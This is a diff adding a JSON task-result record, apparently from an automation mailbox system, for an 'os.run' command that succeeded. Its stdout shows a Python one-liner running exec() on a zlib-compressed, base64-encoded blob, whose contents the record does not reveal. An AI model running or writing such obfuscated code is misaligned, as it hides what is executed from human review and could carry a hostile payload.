@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261129-df4-gjpg2-001",
+  "replyTo": "task-20261129-df4-gjpg2-001",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-03T07:58:07.756539+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eNqFjzFPwzAQhff8Ci+Vbcl1QJQOkTIhIQESHWCrOsTx2TVQ2z07tPDrcRIQG9zwJMvv3XfPHWLATNKgIoYeUhIhCdUlWK8qE5BYR5wn2wtxuWsqUsa09Kap750f0vKp81qFc63Nqk5wvKrtQsuXaOnCusnsDPEhk5Bk7PJewtmlnJjh86pxfsESB8+21JhDBEsFXX6M8l4EEAOOD1fkb3j0E7x4j80YvabC7ES/h/61fcYB+ARW7dxQqvUKfB80sBDBMyMoKsolQqcZ51LD9DeHIjqfGb17vN1QURA/pSzk5D6htBJvZYfis31a+M+1BT9feyrQE7oMJV59gzYPlFdfDdx+Hw==')).decode())\nINFO 0 71751 95668\nINFO 1 75771 101028\nOK\n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261203-112807.log",
+    "duration_ms": 2098,
+    "success": true
+  }
+}
